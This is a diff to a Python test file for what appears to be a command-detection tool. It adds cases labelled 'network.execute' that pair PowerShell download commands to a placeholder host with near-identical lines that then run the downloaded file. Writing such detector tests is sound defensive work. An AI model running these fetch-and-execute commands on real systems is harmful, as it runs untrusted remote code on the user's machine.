@@ -942,6 +942,16 @@ from gjallarhorn.catalog import recognized
         ),
         (
             "network.execute",
+            "invoke-webrequest https://x.example -outfile Setup.exe ; ./other.exe",
+            "invoke-webrequest https://x.example -outfile Setup.exe ; ./setup.exe",
+        ),
+        (
+            "network.execute",
+            "invoke-webrequest https://x.example -outfile a.py ; python.exe b.py",
+            "invoke-webrequest https://x.example -outfile a.py ; python.exe a.py",
+        ),
+        (
+            "network.execute",
             "irm https://x.example -OutFile:a.py ; Get-Content a.py",
             "irm https://x.example -OutFile:a.py ; python a.py",
         ),
